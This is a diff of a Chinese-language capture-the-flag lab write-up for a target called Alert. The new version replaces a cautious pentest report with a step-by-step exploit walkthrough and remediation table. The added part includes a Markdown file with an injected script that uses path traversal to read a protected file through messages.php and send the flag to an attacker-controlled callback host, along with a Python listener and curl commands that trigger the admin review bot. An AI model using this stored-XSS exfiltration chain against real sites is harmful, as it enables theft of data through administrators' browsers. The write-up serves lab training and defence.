@@ -1,75 +1,169 @@
-# Alert 渗透测试报告
+# Alert：Markdown 文档分享中的存储型 XSS 与目录遍历
 
-> 测试范围：授权的 Alert 靶机实例，HTTP 8080/TCP。测试从未认证的外部访客视角开始，目标是验证内部资源的访问控制。测试结果仅适用于下文列出的靶机版本。
+## 信息收集
 
-## 1. 信息收集
-
-访问 `http://<靶机IP>:8080/`，首页是一个 Markdown 在线预览工具。导航栏中的 **Markdown Viewer**、**About** 和 **Contact** 分别提供文档上传、服务介绍和联系团队的功能。
-
-首先查看页面及表单，而不是假设应用使用某个框架或存在某个漏洞：
+打开靶机的 HTTP 服务（8080/TCP）：
 
 ```bash
 export TARGET="http://<靶机IP>:8080"
-curl -i "$TARGET/index.php"
+curl -i "$TARGET/"
 curl -i "$TARGET/index.php?page=contact"
 ```
 
-上传表单使用 `multipart/form-data` 向 `/visualizer.php` 提交名为 `file` 的文件。Contact 表单说明团队成员会定期审阅访客提交的消息，这意味着访客上传的文档不仅可能由自己打开，也可能在另一个用户的浏览器中打开。
+首页是 Markdown Visualizer，允许选择本地的 Markdown 文件进行在线预览。页面顶部还有 About 和 Contact 两个入口。Contact 页面的说明特别值得注意：团队的审阅者会检查用户提交的消息。
 
-由此确定两个值得检查的功能：
+在这里先记下两个事实：站点允许未认证访客提交文档，并且提供审阅者会访问用户提交内容的业务流程。下一步需要分别检查文档能否被其他人访问、渲染过程如何处理不受信任的内容。
 
-- Markdown 文档预览及分享：用户提交的数据如何进入 HTML 页面？
-- 联系表单及后台审阅：受信任的审阅浏览器会不会处理访客控制的文档？
+本报告的实际测试证据来自同版本的隔离环境浏览器 E2E。下文的人工命令是对应的复现步骤，不把源码推断、未执行的探测或示例输出写成真实现场记录。
 
-## 2. Markdown 预览与分享
+## 1. 观察文档上传与分享
 
-先使用普通文档确认上传接口的使用方式。以下为人工检查命令，不冒充已经记录的测试终端输出。
+先创建一份普通 Markdown 文档，确认上传功能和分享页面的正常行为：
 
-```bash
-printf '# Quarterly review\n\nThis is a Markdown document.\n' > note.md
-curl -sS -F 'file=@note.md;type=text/markdown' \
-  "$TARGET/visualizer.php" -o preview.html
-grep -oE '/visualizer\.php\?link_share=[a-zA-Z0-9_.-]+\.md' preview.html
-```
+~~~bash
+$ printf '# Review note\n\nThis is a normal Markdown document.\n' > note.md
+$ curl -sS -F 'file=@note.md;type=text/markdown' "$TARGET/visualizer.php" -o preview.html
+$ grep -oE '/visualizer\.php\?link_share=[a-zA-Z0-9_.-]+\.md' preview.html
+~~~
 
-预览页面提供 Share Markdown 链接，`link_share` 参数引用服务器保存的文档。重新访问分享地址时，应用再次读取并渲染相同的文件，而不是复用上传者浏览器中的临时预览。
+上传处理程序会将文件保存到 uploads 目录，并生成随机文件名。预览页面会显示带有 link_share 参数的分享地址。保存这个路径：
 
-这使得用户控制的数据具有持久性。如果渲染结果被直接作为 HTML 插入页面，其中的活动内容就可能影响随后查看该文档的访问者。
+~~~bash
+$ export SHARE_PATH="$(grep -oE '/visualizer\.php\?link_share=[a-zA-Z0-9_.-]+\.md' preview.html | head -n 1)"
+$ printf '%s\n' "$SHARE_PATH"
+$ curl -i "$TARGET$SHARE_PATH"
+~~~
 
-通过隔离环境中的浏览器 E2E 测试，已经确认上传包含活动 HTML 的 Markdown 后，分享页面仍然保留了脚本相关内容。PHP 应用使用 Python-Markdown 3.7 将上传内容转换为 HTML，随后直接输出转换结果，没有执行 HTML 净化。
+重新打开分享地址，检查是否能够看到原文。此时已经确定分享依赖服务端保存的 Markdown 文件，而非上传者本地浏览器的状态。
 
-这里涉及的是存储型跨站脚本（Stored XSS），不是服务器端 PHP 代码执行。HTTP 客户端可以检查返回的 HTML，但不能单凭 `curl` 的响应证明 JavaScript 已在浏览器中执行。还需要验证实际浏览器行为。
+HTML 是 Markdown 可能支持的内容。可以先上传只包含无害 HTML 标记的文档，观察预览返回的 HTML，判断渲染器是否保留原始标签。该探测是人工验证建议，历史 E2E 未单独记录这一步。
 
-## 3. 审阅流程与内部访问边界
+渲染器保留普通 HTML 并不一定意味着脚本能够执行。还应当检查活动内容是否被过滤、是否在真正的浏览器中执行。已通过的 E2E 包含带活动 HTML 的 Markdown 上传、分享页重新打开及真实 Chromium 执行，因此能够确认这里存在存储型 XSS，而不是仅仅根据使用 Markdown 就认定有漏洞。
 
-Contact 表单接受邮箱和消息内容。提交后应用将消息交给后台审阅流程。后台浏览器打开有效的 Markdown 分享链接，因此存在一个跨用户的信任边界：普通访客控制文档内容，而审阅者在另一个安全上下文中加载该文档。
+## 2. 消息审阅与访问控制
 
-本靶机另有一个消息读取接口 `/messages.php`。该接口不在首页导航中；本次验证是在已知接口的条件下进行的，不能据此声称已通过目录枚举发现它。
+Contact 表单的邮箱和消息字段分别提交给 `contact.php`。这里的关注点不在表单本身，而在后台审阅者会打开提交的链接。
 
-对该接口发起直接请求：
+消息读取接口 `/messages.php` 不在公开导航中。本次 E2E 在已知该接口的情况下验证访问边界，不能据此声称通过目录扫描发现了它。对于完全黑盒的测试，接口的发现过程仍需要另行记录。
 
 ```bash
 curl -i "$TARGET/messages.php"
 ```
 
-实际 E2E 断言外部请求返回 HTTP 403。这个结果表明，仅凭普通访客的网络位置，不能直接读取消息。
+已执行测试明确断言外部请求返回 HTTP 403。也就是说，普通访客直接请求消息页面被拒绝。受保护页面的访问控制值得在审阅者的浏览器上下文中进一步检查。
 
-但接口的授权条件实际上只有请求来源地址是否为回环地址。审阅程序运行在靶机内部，它加载文档时使用本机 HTTP 服务。因此，即使界面上没有授权访客查看消息，访客控制的脚本仍可能在后台浏览器的同源上下文中访问该接口。
+## 3. 复现已验证的浏览器利用链
 
-## 4. 端到端漏洞验证
+### 接收浏览器测试结果
 
-在专用的隔离测试网络中，使用真实浏览器验证上述两个攻击面能否组合形成安全影响。验证过程包括：
+管理员 Chromium 在靶机容器内运行。要接收浏览器读取到的内容，需要准备一个从靶机网络可达的 HTTP 接收端。优先使用攻击沙箱在 Lab VPN/内网中的地址，不要使用无法从靶机访问的本地回环地址。
 
-1. 外部访客上传包含活动 HTML 的 Markdown。
-2. 重新打开生成的分享地址，确认服务器保存并返回了相关内容。
-3. 通过正常 Contact 表单提交分享链接。
-4. 后台 Chromium 执行文档中的 JavaScript，从其本机访问上下文访问消息读取接口。
-5. 消息读取接口处理文件名参数时没有限制解析后的目标路径必须位于消息目录中，该目录边界因此被绕过。
-6. 测试接收端收到预期的 Web Flag，并与该实例的版本化 Flag 完整比对。
+~~~bash
+$ ip -4 addr show tun0
+~~~
 
-上述验证采用的是既有的、由授权测试代码明确指定的受保护文件路径，并非从公开页面逐步发现文件位置的黑盒测试。当前证据不能证明完全未知路径的外部访客能够自行定位该文件；这里不编造文件枚举结果或假设其他可读文件存在。
+如果环境使用其他 VPN 接口，使用该接口地址；也可以通过到目标的路由查看攻击端出接口：
 
-隔离测试的实际日志记录：
+~~~bash
+$ ip route get <TARGET_IP>
+~~~
+
+先在运行监听程序的终端中设置攻击沙箱在 Lab VPN/内网中可达的地址。不要使用公网地址，也不要绑定到 0.0.0.0；下面的监听程序只绑定到这个内网 IP，并仅接受 /browser-proof 路径：
+
+~~~bash
+$ export CALLBACK_IP="<ATTACKBOX_VPN_IP>"
+~~~
+
+~~~bash
+$ cat > listener.py <<'PY'
+import os
+from http.server import BaseHTTPRequestHandler, HTTPServer
+from urllib.parse import urlsplit, parse_qs
+
+class Handler(BaseHTTPRequestHandler):
+    def do_GET(self):
+        parsed = urlsplit(self.path)
+        values = parse_qs(parsed.query)
+        if parsed.path == "/browser-proof":
+            value = values.get("flag", [""])[0]
+            print("Browser callback:", value, flush=True)
+        self.send_response(204)
+        self.end_headers()
+
+    def log_message(self, *_):
+        pass
+
+HTTPServer((os.environ["CALLBACK_IP"], 9090), Handler).serve_forever()
+PY
+$ python3 listener.py
+~~~
+
+如果上传与 Contact 请求在另一个终端执行，也在该终端设置相同的 CALLBACK_IP：
+
+~~~bash
+$ export CALLBACK_IP="<ATTACKBOX_VPN_IP>"
+~~~
+
+确保靶机能够通过 Lab VPN/内网路由访问该 IP 的 9090/TCP，并由 ACL/主机防火墙限制来源；不要在公网接口开放此监听端口。
+
+### 上传测试文档
+
+创建包含原始 HTML 的 Markdown 文档。脚本在打开分享页面的浏览器中请求 messages.php，再把响应中的 Flag 发送到攻击沙箱的接收端：
+
+~~~bash
+$ cat > xss.md <<'MD'
+# Shared review document
+
+<script>
+fetch("/messages.php?file=../../../opt/alert/private/web-flag.txt")
+  .then(response => response.text())
+  .then(body => {
+    const match = body.match(/TTP\{[a-z2-7]{16}\}/);
+    if (match) {
+      fetch("http://CALLBACK_IP:9090/browser-proof?flag=" + encodeURIComponent(match[0]));
+    }
+  });
+</script>
+MD
+$ sed -i "s/CALLBACK_IP/$CALLBACK_IP/g" xss.md
+$ curl -sS -F 'file=@xss.md;type=text/markdown' "$TARGET/visualizer.php" -o xss-preview.html
+$ export SHARE_PATH="$(grep -oE '/visualizer\.php\?link_share=[a-zA-Z0-9_.-]+\.md' xss-preview.html | head -n 1)"
+$ printf '%s\n' "$SHARE_PATH"
+$ curl -i "$TARGET$SHARE_PATH"
+~~~
+
+这里的关键不是 Markdown 语法本身，而是渲染器允许原始 HTML 进入页面。脚本只有在真实浏览器中打开分享页面时才会执行。普通 curl 请求只能取得 HTML，不能代替浏览器执行 JavaScript。
+
+### 通过正常业务触发审阅
+
+Contact 表单会将消息保存到靶机的 messages 目录，并向本地队列写入审阅任务。Bot 从消息中识别受支持的分享链接，再使用真实 Chromium 打开该分享页面。
+
+提交包含分享地址的消息：
+
+~~~bash
+$ curl -i -X POST "$TARGET/contact.php" \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data-urlencode 'email=reviewer@example.com' \
+  --data-urlencode "message=Please review http://alert.htb$SHARE_PATH"
+~~~
+
+Contact 处理程序成功时返回 HTTP 303，位置为 `/index.php?page=contact&status=sent`。E2E 验证了跳转后出现消息已接收的确认信息。这里的 alert.htb 是 Bot 链接识别规则接受的主机名；Bot 实际打开时只提取 URL 的路径和查询参数，再访问靶机内部的 127.0.0.1:8080，因此不要求攻击沙箱解析该主机名。
+
+等待管理员审阅。Bot 每秒检查队列，打开分享页面后，页面脚本会在管理员浏览器上下文中执行。
+
+### 验证目录边界
+
+messages.php 的访问控制只检查 HTTP 请求的 REMOTE_ADDR 是否为 127.0.0.1 或 ::1。普通玩家的直接请求来自 VPN/容器网络地址，因此得到 403；管理员 Chromium 由靶机本地启动，访问同一服务时连接到 127.0.0.1，能够通过这项检查。
+
+通过检查后，messages.php 将 file 参数直接拼接到消息目录，再调用 file_get_contents。程序没有规范化路径或限制最终文件必须位于消息目录，因此相对路径中的 ../ 可以越过原目录并读取 Web Flag 文件。
+
+这两个缺陷承担不同职责：Stored XSS 让攻击者控制管理员浏览器中的脚本；Loopback 检查提供了访问位置限制；Path Traversal 则突破消息目录的文件范围。管理员浏览器把读取结果发送到攻击者控制的接收端，完成数据回传。
+
+上面的受保护文件路径来自已知测试条件，并非本次黑盒侦察中枚举得到。该限制不影响对指定文件读取漏洞的验证，但不能用这条证据声称已经发现任意未知敏感文件。
+
+## 4. 实际测试结果
+
+历史隔离测试的接收端收到与实例实际 Flag 完全一致的值。真实 CI 日志如下：
 
 ```text
 [1/7] Public site and loopback-only message reader
@@ -82,53 +176,23 @@ PASS: stored XSS -> admin Chromium -> loopback traversal -> exact Web Flag
 [7/7] Stop callback server
 ```
 
-该证据表明测试确实通过了应用的上传、分享、消息提交及实际浏览器审阅流程，而非直接从容器读取 Flag。Flag 的具体值不在报告中公开。
+复现时提交本次实例实际回传的 Web Flag，不使用固定答案。该链路的安全影响是在未认证外部访客的控制下，通过后台浏览器间接读取指定的受保护文件。没有证据表明取得了 SSH 会话或 root 权限，因此报告不添加 User 或 Root 阶段。
 
-## 5. 安全发现及影响
+## 5. 漏洞分析及修复建议
 
-| 编号 | 发现 | 风险 | 验证状态 |
-| --- | --- | --- | --- |
-| ALT-01 | Markdown 渲染未隔离不受信任的 HTML（CWE-79） | 高（组合利用） | 已验证 |
-| ALT-02 | 消息读取接口仅依赖回环来源判断访问权限 | 高（组合利用） | 已验证公开请求被拒绝、内部浏览器可访问 |
-| ALT-03 | 消息文件读取缺少目录边界校验（CWE-22） | 高（组合利用） | 已验证指定受保护文件可被读取 |
+| 发现 | 受影响的安全边界 | 修复措施 |
+| --- | --- | --- |
+| 存储型 XSS（CWE-79） | 不可信 Markdown 内容进入其他访问者的浏览器 | 净化渲染后的 HTML，或禁用不受信任的活动内容 |
+| 仅依赖回环来源的访问控制 | 网络位置被错误地视为请求者的身份 | 对内部接口执行主体与对象级授权，隔离文档审阅和敏感服务 |
+| 目录遍历（CWE-22） | 读取文件时没有限制最终路径 | 使用消息 ID 映射文件并执行目录边界及权限检查 |
 
-风险评级按本靶机实际验证的机密性影响确定，不将各缺陷的组合影响重复计算为独立的高风险事件。
+三个问题共同造成已验证的机密性影响。修复后应分别验证正常 Markdown 预览和分享功能不受影响、活动 HTML 不能执行、未授权请求不能访问消息、异常文件名不能越出允许目录，并重新执行完整隔离验收。
 
-### ALT-01：存储型 XSS
+---
 
-服务允许用户上传 Markdown，扩展名和文件大小检查只能限制文件形式，不能确保内容安全。渲染器接受原始 HTML，应用将渲染结果直接插入页面，导致访客控制的脚本可以在以后打开同一文档的浏览器中运行。
+## 验证记录
 
-影响：当站点内部审阅者打开分享地址时，脚本可以利用其浏览器的同源访问能力。直接证据来自隔离环境中的真实 Chromium 执行结果。
-
-### ALT-02：访问位置被当作授权凭据
-
-`messages.php` 仅判断请求是否来自本机回环地址，没有进一步验证该请求是否由获准读取消息的主体发起。
-
-影响：本地浏览器是一个潜在的代理。外部访客若能影响它执行的脚本，原先仅允许本机请求的服务就可能通过浏览器被间接访问。
-
-### ALT-03：目录遍历导致受保护文件读取
-
-应用把请求中的文件名直接连接到消息目录，然后读取目标文件。缺少规范化后的路径检查及基于业务数据的访问授权。
-
-影响：在请求通过来源检查后，可以访问消息目录之外、PHP 服务进程有权读取的文件。测试已证实指定 Web Flag 文件被读取。对其他文件的访问、任意代码执行、SSH 登录及系统权限提升均不属于本次证据确认的结论。
-
-## 6. 修复建议及复测标准
-
-| 修复 | 验收要求 |
-| --- | --- |
-| 对 Markdown 渲染结果进行基于允许列表的 HTML 净化，或禁用不可信原始 HTML | 普通 Markdown 正常显示；活动 HTML 不执行，分享功能保持正常 |
-| 将不可信文档审阅环境与敏感服务隔离 | 审阅浏览器无法使用其位置或会话访问内部消息 API |
-| 为消息接口实施主体与对象级授权 | 未授权请求无论来自外部还是回环地址均不能读取消息 |
-| 用服务端消息 ID 映射实际文件，验证目标路径在允许目录内 | 合法消息可读取；越界路径及异常文件名被拒绝 |
-| 最小化 Web 进程的文件访问权限 | 无关的敏感文件不向 Web 服务进程开放 |
-
-复测应从全新靶机开始，以未认证访客的身份重复正常上传、分享和审阅操作，分别验证每项控制，并确认原有组合路径无法再读取受保护数据。
-
-## 7. 验证依据和范围限制
-
-- 源码基线：[`c79a32542e2c0869098371dbe2489cc3f85cf051`](https://github.com/10010100111000/AttackBoxModule/commit/c79a32542e2c0869098371dbe2489cc3f85cf051)。
-- 实际 E2E：[GitHub Actions #50364114050](https://github.com/10010100111000/AttackBoxModule/actions/runs/50364114050)（成功），测试提交为 `8af851566aac0ec4c878333d5873af6e74028af4`。其 Alert 靶机文件与本报告源码基线逐文件哈希一致。
-- 已登记镜像：`ghcr.io/10010100111000/attackbox-labs:alert-v1.0.0`；镜像摘要 `sha256:32dbf2f7fc0a2294ecf812ac90bb26ce976a6522d818cee57d54b97f63e70016`。发布记录：[GitHub Actions #50456879205](https://github.com/10010100111000/AttackBoxModule/actions/runs/50456879205)。该发布提交的 Alert 文件与本报告基线一致。
-- 本次结论来自同版本靶机代码与真实隔离环境 CI 记录。未核实平台当前分配给玩家的实际镜像摘要和 VPN 回传条件，因此不能将隔离环境的通过结果表述为对当前线上实例的重新测试。
-- 本靶机只有已验证的 Web 目标（Blind Review）；本报告不添加无证据支持的 User 或 Root 阶段。
-
+- 实际测试：[CI #50364114050](https://github.com/10010100111000/AttackBoxModule/actions/runs/50364114050)，成功；测试提交 `8af851566aac0ec4c878333d5873af6e74028af4`。
+- 报告基线：[c79a32542e2c0869098371dbe2489cc3f85cf051](https://github.com/10010100111000/AttackBoxModule/commit/c79a32542e2c0869098371dbe2489cc3f85cf051)，本靶机文件与测试提交逐项哈希一致。
+- [测试代码](https://github.com/10010100111000/AttackBoxModule/blob/c79a32542e2c0869098371dbe2489cc3f85cf051/labs/alert/tests/browser_proof.py)：验证外部拒绝、活动 HTML 上传、分享、审阅、真实浏览器及实例 Flag。
+- 仍待人工确认：黑盒发现消息接口与目标文件位置的过程，以及当前平台实例镜像身份和 VPN 回传是否可达。本文不冒充线上实测记录。
